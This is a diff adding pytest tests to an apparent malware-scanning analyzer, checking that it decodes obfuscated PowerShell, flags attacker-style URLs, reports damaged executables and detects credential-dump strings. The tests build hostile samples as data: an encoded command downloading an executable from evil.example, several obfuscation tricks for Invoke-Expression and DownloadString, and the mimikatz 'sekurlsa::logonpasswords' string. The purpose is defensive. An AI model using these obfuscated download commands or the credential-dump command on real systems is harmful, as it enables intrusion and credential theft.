@@ -1,5 +1,6 @@
 """Static scoring (A9): combinations score, single common APIs and strings do not."""
 import shutil
+from pathlib import Path
 
 import pytest
 
@@ -498,3 +499,96 @@ def test_patch_log_is_not_a_license_script(tmp_path):
     assert analyzer.inspect_installer_config(tmp_path / "notes.txt", ".txt", text) == []
     found = analyzer.inspect_installer_config(tmp_path / "RunOnce.cmd", ".cmd", text)
     assert found and found[0]["category"] == "Kurulum / Lisans Müdahale Betiği"
+
+
+# ---------------------------------------------------------------- hidden commands, addresses, damaged and big files
+_PAYLOAD = "Invoke-WebRequest https://evil.example/a.exe"
+
+
+def _b64(text):
+    import base64
+    return base64.b64encode(text.encode("utf-16le")).decode()
+
+
+@pytest.mark.parametrize("flag", ["-e", "-ec", "-en", "-enco", "/enc", "/EncodedCommand", "\u2013enc", "-EncodedCommand"])
+def test_every_spelling_of_encodedcommand_is_decoded(tmp_path, flag):
+    f = tmp_path / "a.cmd"
+    f.write_text(f"powershell.exe -NoP {flag} {_b64(_PAYLOAD)}\n", encoding="utf-8")
+    res = analyzer.analyze_single_file(str(f), {"status": "NotSigned"})
+    assert any(_PAYLOAD in s["decoded"] for s in res["deobfuscated_snippets"])
+    assert any(x["category"].startswith("Gizli Komut") for x in res["string_findings"])
+
+
+@pytest.mark.parametrize("line", ["powershell -Encoding utf8 x", "powershell -ErrorAction Stop", "powershell -ExecutionPolicy Bypass -File a.ps1"])
+def test_other_switches_starting_with_e_are_not_encoded_commands(line):
+    assert not analyzer.match_string_signatures(line)
+
+
+def test_script_inside_a_script_is_decoded(tmp_path):
+    import base64
+    import zlib
+    twice = f"powershell -enc {_b64('powershell -e ' + _b64(_PAYLOAD))}"
+    assert [s["decoded"] for s in analyzer.deobfuscate_script(twice)][-1] == _PAYLOAD
+    z = zlib.compressobj(9, zlib.DEFLATED, 31)
+    packed = base64.b64encode(z.compress(_PAYLOAD.encode()) + z.flush()).decode()
+    assert analyzer.deobfuscate_script(f"[Convert]::FromBase64String('{packed}')")[0]["decoded"] == _PAYLOAD
+
+
+@pytest.mark.parametrize("text,word", [
+    ("I`nv`oke-Exp`ression $x", "Invoke-Expression"), ("$a='Down'+'load'+'String'", "DownloadString"),
+    ('CreateObject("WScr" & "ipt.Sh" & "ell")', "WScript.Shell"), ('Chr(87)&Chr(83)&Chr(99)&"ript.Shell"', "WScript.Shell"),
+    ("eval(String.fromCharCode(87,83,99,114,105,112,116,46,83,104,101,108,108))", "WScript.Shell"),
+    (r"var a='\x68\x74\x74\x70\x3a\x2f\x2fevil.example'", "http://evil.example"),
+    ("'{1}{0}' -f 'String','Download'", "DownloadString"), ("[char]105+[char]101+[char]120", "iex")])
+def test_words_cut_into_pieces_are_put_together(text, word):
+    assert any(word in s["decoded"] for s in analyzer.deobfuscate_script(text))
+    assert not analyzer.deobfuscate_script(text, allow_caret=False)          # not for programs
+
+
+def test_ordinary_scripts_have_nothing_to_put_together():
+    assert analyzer.deobfuscate_script("var a = 'text' + 'here';\npowershell -File a.ps1\n'{0} files' -f 'three'") == []
+
+
+def test_addresses_are_judged_by_their_host_and_keep_their_order():
+    text = ("http://evil.example/microsoft.com https://microsoft.com.evil.example/x http://crl.evil.example/a.crl "
+            "https://www.microsoft.com/x http://ocsp.digicert.com/ http://www.w3.org/2000/svg https://www.microsoft.com@c2.example/a. "
+            "http://evil.example/microsoft.com http://localhost/x")
+    assert analyzer.extract_interesting_urls(text) == [
+        "http://evil.example/microsoft.com", "https://microsoft.com.evil.example/x", "http://crl.evil.example/a.crl",
+        "https://www.microsoft.com@c2.example/a"]
+
+
+def test_damaged_program_is_reported(tmp_path):
+    f = tmp_path / "setup.exe"
+    head = bytearray(b"MZ" + b"\x00" * 0x3A + (0x80).to_bytes(4, "little"))
+    f.write_bytes(bytes(head) + b"\x00" * (0x80 - len(head)) + b"PE\x00\x00" + b"\xff" * 40)
+    res = analyzer.analyze_single_file(str(f), {"status": "NotSigned"})
+    assert any(x["category"] == "Bozuk Program Yapısı" for x in res["format_findings"]) and res["risk_score"] >= 20
+    f.write_bytes(b"MZ but only a text")
+    res = analyzer.analyze_single_file(str(f), {"status": "NotSigned"})
+    assert res["format_findings"][0]["points"] == 10
+    g = tmp_path / "note.txt"
+    g.write_text("MZ is how programs start")
+    assert analyzer.analyze_single_file(str(g), {"status": "NotSigned"})["format_findings"] == []
+
+
+def test_middle_of_a_big_file_is_scanned_as_a_weak_sign(tmp_path):
+    f = tmp_path / "big.bin"
+    with open(f, "wb") as fh:
+        fh.truncate(60 * 1024 * 1024)
+        fh.seek(35 * 1024 * 1024)
+        fh.write(b"sekurlsa::logonpasswords")
+    res = analyzer.analyze_single_file(str(f), {"status": "NotSigned"})
+    hit = next(m for m in res["yara_matches"] if m["rule"] == "SafeBox_LSASS_Credential_Dump")
+    assert hit["severity"] == "medium" and "orta bölümünde" in hit["description"]
+
+
+def test_monitor_and_host_agree_on_encoded_commands():
+    import re
+    ps = (Path(analyzer.__file__).parent / "sandbox" / "Inside-Sandbox.ps1").read_text(encoding="ascii")
+    rx = re.search(r"^\$SuspiciousCmdRx = '(.+)'\r?$", ps, re.M).group(1).replace("''", "'")
+    rx = re.compile(rx)
+    for cmd in ("powershell -e " + _b64("whoami"), "pwsh /ENCO " + _b64("whoami"), "powershell -w h -c x", "x.exe -enc AAAA"):
+        assert rx.search(cmd), cmd
+    for cmd in ("robocopy /e LongFolderName12 D:\\x", "powershell -Encoding utf8longvalue123", "powershell -ExecutionPolicy Bypass -File longname1234.ps1"):
+        assert not rx.search(cmd), cmd
